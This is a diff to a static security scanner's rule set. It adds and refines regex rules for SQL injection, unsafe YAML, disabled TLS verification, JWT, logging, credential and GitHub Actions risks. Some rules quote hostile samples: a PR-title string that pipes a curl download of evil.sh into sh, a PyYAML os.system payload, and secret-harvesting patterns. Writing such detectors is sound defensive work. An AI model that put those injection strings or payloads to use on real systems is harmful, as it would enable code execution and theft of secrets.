@@ -108,6 +108,16 @@ class Hit:
         return self.extra_severity or self.rule.severity
 
 
+# SQL statement shapes, in upper or lower case but not sentence case, so that
+# prose such as f"Update the connection: {err}" doesn't look like SQL.
+SQL_SHAPE = (
+    r"(?-i:(?:SELECT|select)\b.*?\b(?:FROM|from)\b|(?:INSERT|insert)\s+(?:INTO|into)\b"
+    r"|(?:UPDATE|update)\s+[\w.\"`{}]+\s+(?:SET|set)\b|(?:DELETE|delete)\s+(?:FROM|from)\b|(?:MERGE|merge)\s+(?:INTO|into)\b)"
+)
+# Schema migrations interpolate table and column names they define themselves.
+MIGRATIONS = ("**/migrations/**", "**/alembic/**", "**/migrate/**")
+
+
 def _re(p: str, flags: int = 0) -> re.Pattern[str]:
     return re.compile(p, flags)
 
@@ -147,18 +157,19 @@ RULES: list[Rule] = [
         good=(("a.py", "model.eval()"), ("a.py", "ast.literal_eval(text)"), ("a.js", "regex.exec(s)")),
     ),
     Rule(
-        "sql-string-build", "SQL query built from a string", "critical", "medium", "CWE-89", "A05:2025 Injection", CODE,
+        "sql-string-build", "SQL query built from a string", "major", "medium", "CWE-89", "A05:2025 Injection", CODE,
         _re(
             r"(?:\.(?:execute|executemany|executescript|raw|query|queryRaw|\$queryRawUnsafe|\$executeRawUnsafe|executeQuery|executeUpdate|prepareStatement|exec|Exec|Query|QueryRow|QueryContext|ExecContext|where|find_by_sql|createQuery|createNativeQuery)\s*\(\s*"
             r"(?:f[\"']|`[^`]*\$\{|[\"'][^\"']*[\"']\s*(?:%\s*[\w(]|\+\s*\w|\.format\()|\"[^\"]*#\{|\$\"|fmt\.Sprintf\())"
             r"|\btext\(\s*f[\"']"
-            r"|f\"\s*(?:SELECT|INSERT|UPDATE|DELETE|MERGE)\b[^\"]*\{|f'\s*(?:SELECT|INSERT|UPDATE|DELETE|MERGE)\b[^']*\{"
+            r"|f\"\s*" + SQL_SHAPE + r"[^\"]*\{|f'\s*" + SQL_SHAPE + r"[^']*\{"
             r"|(?:mysql_query|mysqli_query|pg_query)\s*\([^)]*\$_(?:GET|POST|REQUEST|COOKIE)",
             re.IGNORECASE,
         ),
         "An attacker who controls an interpolated value can close the quote and add their own SQL: read other users' data, bypass login, or drop tables (sqlmap automates this).",
         "Use parameters: `cur.execute(\"SELECT * FROM t WHERE id = %s\", (id,))`, `db.query('... WHERE id = $1', [id])`, `PreparedStatement.setString`. Table or column names must come from an allow-list.",
         unless=_re(r"\b(?:sql\.Identifier|quote_ident|escape_identifier)\b"),
+        exclude_files=MIGRATIONS,
         bad=(
             ("a.py", "cur.execute(f\"SELECT * FROM users WHERE name = '{name}'\")"),
             ("a.py", "cursor.execute(\"DELETE FROM t WHERE id = %s\" % uid)"),
@@ -271,6 +282,9 @@ RULES: list[Rule] = [
         _re(r"\byaml\.(?:load|load_all)\((?!.*Loader\s*=\s*(?:yaml\.)?(?:C?SafeLoader|BaseLoader))|\byaml\.unsafe_load\(|\bYAML\.load\((?!.*permitted_classes)"),
         "PyYAML's full and unsafe loaders build arbitrary Python objects, so a crafted YAML file runs code (`!!python/object/apply:os.system`).",
         "Use `yaml.safe_load(...)` (or `Loader=yaml.SafeLoader`).",
+        # A project's own loader class (UniqueKeyLoader, _YAML_LOADER) is usually a
+        # SafeLoader subclass; only the stock unsafe loaders are certain.
+        unless=_re(r"(?:Loader\s*=\s*|,\s*)(?!(?:yaml\.)?(?:Full|Unsafe)?Loader\b)[A-Za-z_][\w.]*(?i:loader)\b"),
         bad=(("a.py", "cfg = yaml.load(f, Loader=yaml.FullLoader)"), ("a.py", "yaml.unsafe_load(text)")),
         good=(("a.py", "cfg = yaml.safe_load(f)"), ("a.py", "yaml.load(f, Loader=yaml.SafeLoader)")),
     ),
@@ -297,6 +311,7 @@ RULES: list[Rule] = [
         _re(r"\bmark_safe\(|\|\s*safe\b|\{%\s*autoescape\s+(?:off|false)|autoescape\s*=\s*False|\bMarkup\(\s*(?:f[\"']|[a-z_])|\.html_safe\b|\braw\(\s*[a-z@]|<%==|\btemplate\.(?:HTML|JS|URL)\(\s*[a-zA-Z_]|th:utext|escapeXml\s*=\s*\"false\""),
         "Turning escaping off for a value that users can influence lets them inject script into everyone's page.",
         "Keep autoescaping on; build safe HTML with the framework's helpers (`format_html`, `content_tag`).",
+        unless=_re(r"\|\s*(?:dump|tojson|json|to_json)\s*\|\s*safe|\btojson\b"),
         bad=(("a.py", "return mark_safe(user.bio)"), ("page.html", "<p>{{ comment | safe }}</p>"), ("a.go", "return template.HTML(input)")),
         good=(("a.py", "return format_html('<b>{}</b>', name)"),),
     ),
@@ -362,6 +377,8 @@ RULES: list[Rule] = [
         ),
         "Anyone on the network path (public Wi-Fi, a compromised proxy) can read and change the traffic, including credentials, without being noticed.",
         "Keep verification on. For a private CA, point the client at its certificate (`verify=\"/path/ca.pem\"`, `NODE_EXTRA_CA_CERTS`).",
+        unless=_re(r"\?\s*[{(\w]|\bif\b.*\belse\b|\.get\([^)]*CERT_NONE|^\s*(?:from|import)\s|description\s*[=:]|help\s*=|[\"']CERT_NONE[\"']\s*:|\bif\s*\(?\s*!?[\w.]*insecure"),
+        exclude_files=("*.example", "*.sample", "*.md", "*.rst"),
         bad=(("a.py", "requests.get(url, verify=False)"), ("a.go", "tls.Config{InsecureSkipVerify: true}"), ("a.js", "new https.Agent({ rejectUnauthorized: false })"), ("x.sh", "curl -k https://example.com/install.sh")),
         good=(("a.py", "requests.get(url, verify=CA_BUNDLE)"),),
     ),
@@ -392,7 +409,7 @@ RULES: list[Rule] = [
         good=(("a.py", "token = secrets.token_urlsafe(32)"), ("a.py", "delay = random.random() * 2")),
     ),
     Rule(
-        "jwt-unverified", "JWT accepted without checking its signature", "critical", "high", "CWE-347", "A07:2025 Authentication Failures", CODE,
+        "jwt-unverified", "JWT read without checking its signature", "major", "medium", "CWE-347", "A07:2025 Authentication Failures", CODE,
         _re(r"[\"']?verify_signature[\"']?\s*:\s*False|jwt\.decode\([^)]*verify\s*=\s*False|algorithms\s*[=:]\s*\[?[^\]\n]*[\"']none[\"']|ignoreExpiration\s*:\s*true|\.setSkipSignatureVerification|parseUnverified|ParseUnverified|jwt\.decode\([^)]*complete\s*:\s*true"),
         "Anyone can forge a token (change `sub` to an admin's ID, set `alg: none`) and the server will accept it; jwt_tool does this automatically.",
         "Always verify with a fixed algorithm list and the expected key: `jwt.decode(token, key, algorithms=[\"HS256\"])`, `jwt.verify(token, key, { algorithms: ['RS256'] })`.",
@@ -401,16 +418,19 @@ RULES: list[Rule] = [
     ),
     Rule(
         "timing-unsafe-compare", "Secret compared with ==", "minor", "medium", "CWE-208", "A07:2025 Authentication Failures", CODE,
-        _re(r"(?i)\b\w*(?:token|signature|hmac|digest|api_?key|secret)\w*\s*(?:===?|!==?)\s*(?:[\w.\[\]'\"]+)(?<!None)(?<!null)(?<!undefined)\s*(?:$|[):;&|]|and|or)"),
+        _re(r"(?i)\b\w*(?:token(?!iz)|signature|hmac|api_?key|secret)\w*\s*(?:===?|!==?)\s*(?:[\w.\[\]'\"]+)(?<!None)(?<!null)(?<!undefined)\s*(?:$|[):;&|]|and|or)"),
         "`==` stops at the first different byte, so response timing reveals how much of a guessed signature or token is right.",
         "Compare with `hmac.compare_digest`, `crypto.timingSafeEqual`, `subtle.ConstantTimeCompare` or `MessageDigest.isEqual`.",
-        unless=_re(r"compare_digest|timingSafeEqual|ConstantTimeCompare|isEqual|==\s*(?:None|null|undefined|0|''|\"\")|len\(|\.length"),
+        unless=_re(r"compare_digest|timingSafeEqual|ConstantTimeCompare|isEqual|[!=]==?\s*(?:None|null|undefined|true|false|True|False|0|''|\"\")\b|len\(|\.length"
+                   r"|[!=]==?\s*[\w.]*\b[A-Z][A-Z0-9_]{2,}\s*(?:$|[):;&|])"
+                   r"|\.(?:where|filter|filter_by|join|outerjoin|on|some|find|filter)\(|(?i:(?:token|secret|key|signature)_?(?:id|ids|type|name|prefix|count|len|state|status|kind|source|generation|calls|version|hash|hashes)\b)"
+                   r"|[!=]==?\s*[\"'][a-z_ -]{0,40}[\"']|[\"'][a-z_ -]{0,40}[\"']\s*[!=]==?|\.id\b|\bstate\b"),
         bad=(("a.py", "if signature == expected_sig:"), ("a.js", "if (token === storedToken) {")),
         good=(("a.py", "if hmac.compare_digest(signature, expected_sig):"), ("a.py", "if token is None:")),
     ),
     Rule(
         "hardcoded-credential", "Credential written in the code", "major", "medium", "CWE-798", "A07:2025 Authentication Failures", CODE + K8S + DOCKER,
-        _re(r"(?i)\b\w*?(?:password|passwd|pwd|secret|api_?key|access_?key|auth_?token|private_key)\w*\b[\"']?\s*[:=]\s*[\"'][^\"'\s$%{}<>]{8,}[\"']"),
+        _re(r"(?i)\b\w*?(?:password|passwd|pwd|secret|api_?key|access_?key|auth_?token|private_key)(?:_?(?:key|key_base|token|value|confirmation|salt|phrase))?[\"']?\s*[:=]\s*[\"'](?=[^\"'\s]*[0-9!@#^&*+=~?])[^\"'\s$%{}<>\[\]]{8,}[\"']"),
         "Anything in the repository is readable by everyone with access to it and stays in git history; attackers scan public and leaked repositories for these (trufflehog, gitleaks).",
         "Load it from the environment or a secret manager, and rotate the value if it was ever real.",
         unless=_re(r"(?i)example|placeholder|dummy|changeme|change_me|your[_-]|xxxx|\*\*\*|test|fake|sample|redacted|getenv|environ|process\.env|secrets\.|\$\{|<.+>|password_field|_PASSWORD_KEY|i18n|label|placeholder|translation|hint|prompt|message"),
@@ -419,10 +439,14 @@ RULES: list[Rule] = [
     ),
     Rule(
         "sensitive-data-in-logs", "Secret written to logs", "minor", "medium", "CWE-532", "A09:2025 Security Logging & Alerting Failures", CODE,
-        _re(r"(?i)\b(?:log(?:ger)?|logging|console|print|println|printf|puts|fmt\.Print\w*|System\.out\.print\w*)\b[.\w]*\s*\(.*\b(?:password|passwd|secret|token|api_?key|authorization|cookie|credit_?card|ssn)\b"),
+        _re(
+            r"(?i)\b(?:log(?:ger)?|logging|console|print|println|printf|puts|fmt\.Print\w*|System\.out\.print\w*)\b[.\w]*\s*\(.*"
+            r"(?:\{[^}]*\b\w*(?:password|passwd|secret|token|api_?key|authorization|cookie|credit_?card|ssn)\w*\b[^}]*\}"
+            r"|[,+]\s*[\w.\[\]'\"]*(?:password|passwd|secret|token|api_?key|authorization|cookie|credit_?card|ssn)\w*['\"\]]*\s*(?:[,)+]|$))"
+        ),
         "Logs are copied to many systems and kept for a long time; whoever can read them gets the credential.",
         "Log an ID or a masked value instead of the secret.",
-        unless=_re(r"(?i)\b(?:invalid|missing|expired|required|failed|wrong|incorrect|reset|rotat|refresh)\w*\b|mask|redact|\*\*\*|len\("),
+        unless=_re(r"(?i)\b(?:invalid|missing|expired|required|failed|wrong|incorrect|reset|rotat|refresh)\w*\b|mask|redact|\*\*\*|len\(|(?:secret|token|key|password|cookie)_?(?:name|names|id|ids|path|type|arn|ref|url|uri|count|len|expir\w*|ttl|file)\b"),
         bad=(("a.py", "logger.info(f\"login {user} password={password}\")"), ("a.js", "console.log('token', token)")),
         good=(("a.py", "logger.warning(\"invalid token for %s\", user_id)"),),
     ),
@@ -510,6 +534,7 @@ RULES: list[Rule] = [
         _re(r"chmod\s+(?:-R\s+)?(?:0?777|a\+w|o\+w)\b|chmod\(\s*[^,]+,\s*0o?777\b|os\.chmod\([^)]*0o?777|umask\(\s*0?0?0\s*\)|\bS_IWOTH\b"),
         "Any local user or compromised service can change these files, for example to replace a script that later runs as root.",
         "Grant only what's needed (`0644` for files, `0755` for directories and scripts).",
+        unless=_re(r"~\s*(?:stat\.)?S_IW"),
         bad=(("x.sh", "chmod -R 777 /app"), ("a.py", "os.chmod(path, 0o777)")),
         good=(("x.sh", "chmod 755 /app/run.sh"),),
     ),
@@ -530,7 +555,7 @@ RULES: list[Rule] = [
         good=(("a.py", "fd, path = tempfile.mkstemp()"),),
     ),
     Rule(
-        "swallowed-exception", "Error silently ignored", "minor", "high", "CWE-390", "A10:2025 Mishandling of Exceptional Conditions", PY + JS + JAVA + CS,
+        "swallowed-exception", "Error silently ignored", "minor", "medium", "CWE-390", "A10:2025 Mishandling of Exceptional Conditions", PY + JS + JAVA + CS,
         _re(r"^\s*except(?:\s+(?:Exception|BaseException))?\s*:\s*(?:pass|\.\.\.)\s*$|catch\s*\([^)]*\)\s*\{\s*\}|catch\s*\{\s*\}"),
         "Errors in auth, payment or validation code that are swallowed make the code \"fail open\": the check is skipped and the request goes through.",
         "Catch the specific exception you expect, and log or re-raise the rest.",
@@ -551,13 +576,22 @@ RULES: list[Rule] = [
         "gha-script-injection", "Untrusted event text expanded inside a script", "critical", "high", "CWE-94", "A03:2025 Software Supply Chain Failures", WORKFLOWS,
         _re(
             r"\$\{\{\s*(?:github\.event\.(?:issue\.(?:title|body)|pull_request\.(?:title|body|head\.ref|head\.label|head\.repo\.default_branch)|comment\.body|review\.body|review_comment\.body|discussion\.(?:title|body)"
-            r"|pages\.[^}]*page_name|commits\.[^}]*(?:message|author\.(?:email|name))|head_commit\.(?:message|author\.(?:email|name))|workflow_run\.(?:head_branch|display_title|head_commit\.[^}]*))|github\.head_ref|inputs\.[\w-]+)\s*\}\}"
+            r"|pages\.[^}]*page_name|commits\.[^}]*(?:message|author\.(?:email|name))|head_commit\.(?:message|author\.(?:email|name))|workflow_run\.(?:head_branch|display_title|head_commit\.[^}]*))|github\.head_ref)\s*\}\}"
         ),
         "GitHub pastes `${{ }}` values into the script before it runs, so a PR title or branch name like `\"; curl evil.sh | sh; #` runs as code with the job's token and secrets.",
         "Pass the value through an environment variable and quote it: `env: TITLE: ${{ github.event.pull_request.title }}` then `echo \"$TITLE\"`.",
         yaml_blocks=("run", "script"),
         bad=((".github/workflows/ci.yml", "      run: echo \"${{ github.event.pull_request.title }}\""),),
         good=((".github/workflows/ci.yml", "        TITLE: ${{ github.event.pull_request.title }}"),),
+    ),
+    Rule(
+        "gha-input-in-script", "Workflow input expanded inside a script", "minor", "medium", "CWE-94", "A03:2025 Software Supply Chain Failures", WORKFLOWS,
+        _re(r"\$\{\{\s*(?:inputs|github\.event\.inputs)\.[\w-]+\s*\}\}"),
+        "Inputs are pasted into the script before it runs. Only people who can run the workflow set them, but a value with quotes or `;` still runs as shell code, and reusable workflows may be called with less trusted values.",
+        "Pass the input through `env:` and quote it in the script: `env: VERSION: ${{ inputs.version }}` then `\"$VERSION\"`.",
+        yaml_blocks=("run", "script"),
+        bad=((".github/workflows/release.yml", "      run: git tag ${{ inputs.version }}"),),
+        good=((".github/workflows/release.yml", "          VERSION: ${{ inputs.version }}"),),
     ),
     Rule(
         "gha-checkout-pr-head", "Workflow checks out the pull request's code", "major", "medium", "CWE-829", "A03:2025 Software Supply Chain Failures", WORKFLOWS,
@@ -585,11 +619,19 @@ RULES: list[Rule] = [
     ),
     Rule(
         "gha-broad-permissions", "Workflow gets more access than it needs", "major", "high", "CWE-250", "A01:2025 Broken Access Control", WORKFLOWS,
-        _re(r"permissions:\s*write-all|toJSON\(\s*secrets\s*\)|secrets:\s*inherit|ACTIONS_ALLOW_UNSECURE_COMMANDS|allow-unsafe-pr-checkout:\s*true"),
+        _re(r"permissions:\s*write-all|toJSON\(\s*secrets\s*\)|ACTIONS_ALLOW_UNSECURE_COMMANDS|allow-unsafe-pr-checkout:\s*true"),
         "If any step is compromised (a hijacked action, an injected command), it gets every secret and can push code or releases.",
         "Declare `permissions:` per job with only the scopes needed, pass named secrets, and don't enable unsafe commands.",
         bad=((".github/workflows/ci.yml", "permissions: write-all"), (".github/workflows/ci.yml", "          ALL: ${{ toJSON(secrets) }}")),
         good=((".github/workflows/ci.yml", "permissions:\n  contents: read"),),
+    ),
+    Rule(
+        "gha-secrets-inherit", "Reusable workflow gets every secret", "minor", "medium", "CWE-250", "A01:2025 Broken Access Control", WORKFLOWS,
+        _re(r"^\s*secrets:\s*inherit\b"),
+        "`secrets: inherit` hands the called workflow all repository and organization secrets, so a change or compromise there can read any of them.",
+        "Pass only the secrets the called workflow uses: `secrets: { NPM_TOKEN: ${{ secrets.NPM_TOKEN }} }`.",
+        bad=((".github/workflows/release.yml", "    secrets: inherit"),),
+        good=((".github/workflows/release.yml", "    secrets:\n      NPM_TOKEN: ${{ secrets.NPM_TOKEN }}"),),
     ),
     # ------------------------------------------------ containers and infra
     Rule(
@@ -623,7 +665,8 @@ RULES: list[Rule] = [
         _re(r"privileged:\s*true|--privileged\b|hostNetwork:\s*true|hostPID:\s*true|hostIPC:\s*true|allowPrivilegeEscalation:\s*true|/var/run/docker\.sock|runAsUser:\s*0\b|SYS_ADMIN"),
         "A process that breaks out of the app (or an attacker who gets a shell in it) controls the whole node: other containers, host files, cloud credentials.",
         "Drop these settings; run as a non-root user with `allowPrivilegeEscalation: false` and only the capabilities needed.",
-        exclude_files=WORKFLOWS,
+        # CI, dev-container and end-to-end setups mount the Docker socket on purpose.
+        exclude_files=WORKFLOWS + ("**/ci/**", "**/.devcontainer/**", "**/*devcontainer*", "**/*e2e*/**", "**/*e2e*"),
         bad=(("deploy.yaml", "          privileged: true"), ("compose.yml", "      - /var/run/docker.sock:/var/run/docker.sock")),
         good=(("deploy.yaml", "          allowPrivilegeEscalation: false"),),
     ),
